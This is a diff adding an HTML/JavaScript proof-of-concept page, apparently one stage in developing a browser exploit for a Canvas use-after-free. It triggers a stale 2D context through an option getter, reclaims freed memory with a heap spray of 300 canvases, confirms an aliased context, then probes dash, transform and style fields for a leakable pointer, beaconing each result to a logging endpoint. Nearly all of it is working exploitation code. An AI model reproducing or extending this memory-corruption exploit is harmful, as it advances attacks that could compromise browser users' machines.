@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html>
+<body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p841 — the walk forge into the LIVE shared state stack.
+//
+// p840 finding: the dash LENGTH diverges between alias (n=5) and
+// stale (n=10) — the first non-bidirectional read in the whole
+// Canvas UAF channel set. That non-uniform read is a WINDOW into
+// the shared state-stack internals (a field that doesn't sync).
+//
+// p841 measure what that field actually is:
+//   1. reproduce the alias pair
+//   2. set alias dash to N elements, read stale — how long is the
+//      stale's VIEW of the dash at that moment?
+//   3. do it for N=1, 8, 32, 128 — record the stale's n for each
+//   4. if n_stale is a function of N and TIME, the field is the
+//      state-stack's m_dash backing pointer, and the POINTER LIVES
+//      at a deterministic offset from the alias's own view — the
+//      first real addressable pointer inside the shared state.
+//
+// ALSO: the transform marker — if stale's transform reads BACK the
+// exact 6 doubles alias wrote, the shared state is a direct copy
+// without pointer indirection (pure copy), so the stack has no
+// pointer-visible field; if stale reads a STALE COPY (different
+// transform), there's a pointer alias we can chase.
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p841-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT', 'start');
+
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){
+    stale = c.getContext('2d'); return true;
+  }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale) { bk('FAIL', 'no-stale'); return; }
+
+  var ctxs = [];
+  for (var i = 0; i < 300; i++) {
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // A: dash length matrix — set alias dash to N, read stale's n.
+  var SIZES = [1, 4, 8, 16, 32, 64, 128];
+  var observed = [];
+  for (var s = 0; s < SIZES.length; s++){
+    var N = SIZES[s];
+    try{
+      var arr = [];
+      for (var a = 0; a < N; a++) arr.push(1.5 + a);
+      alias.setLineDash(arr);
+    }catch(e){}
+    var n_stale = -1;
+    var first_stale = null;
+    try{
+      var dashS = stale.getLineDash();
+      n_stale = dashS.length;
+      first_stale = dashS.length > 0 ? String(dashS[0]) : '-';
+    }catch(e){}
+    // also read ALIAS's own view (does it see N or N-two or 2N?)
+    var n_alias = -1;
+    try{
+      var dashA = alias.getLineDash();
+      n_alias = dashA.length;
+    }catch(e){}
+    bk('A', 'N=' + N + ' stale_n=' + n_stale + ' first=' + first_stale + ' alias_n=' + n_alias);
+    observed.push([N, n_stale, n_alias]);
+  }
+
+  // B: dash-content bit-exactness — write EXACT bits in alias, read in stale
+  var EB = [];
+  try{
+    var exact = [1.9999990001, 2.0000001, 0.3333, 1e-20, 5e20];
+    alias.setLineDash(exact);
+    var rE = stale.getLineDash();
+    bk('B', 'exact-bits stale_n=' + rE.length);
+    for (var be = 0; be < rE.length; be++) EB.push(String(rE[be]));
+  }catch(e){ bk('B-ERR', String(e).slice(0,60)); }
+
+  // C: transform content — alias writes 64-bit close-to-single-double
+  // markers, stale reads — do bits carry exactly?
+  try{
+    var m = [1.1111111111, 2.2222222222, 3.3333333333, 4.4444444444, 5.5555555555, 6.6666666666];
+    alias.setTransform(m[0], m[1], m[2], m[3], m[4], m[5]);
+    var tr = stale.getTransform();
+    bk('C', 'transform: a=' + tr.a + ' b=' + tr.b + ' c=' + tr.c + ' d=' + tr.d + ' e=' + tr.e + ' f=' + tr.f);
+  }catch(e){ bk('C-ERR', String(e).slice(0,60)); }
+
+  // D: the pointer-visibility candidate — modify the ALIAS via a state
+  // change, then read the state fields via the STALE at the SAME tick
+  // (no msleep) — timing odds of the copy's update lag are the visible
+  // slice of the shared state stack.
+  try{
+    alias.fillStyle = '#aabbcc';
+    var fs_stale = stale.fillStyle;
+    bk('D', 'immediate fillStyle read: ' + fs_stale);  // 'lag' or same?
+    alias.fillStyle = '#dedede';
+    var fs2 = stale.fillStyle;
+    bk('D2', 'second immediate read: ' + fs2);
+  }catch(e){ bk('D-ERR', String(e).slice(0,60)); }
+
+  // E: lineDashOffset variation
+  try{
+    alias.lineDashOffset = 3.14159265;
+    var ld_stale = stale.lineDashOffset;
+    bk('E', 'lineDashOffset stale=' + ld_stale);
+  }catch(e){ bk('E-ERR', String(e).slice(0,60)); }
+
+  bk('DONE', 'matrix complete');
+}
+main();
+</script>
+</body>
+</html>
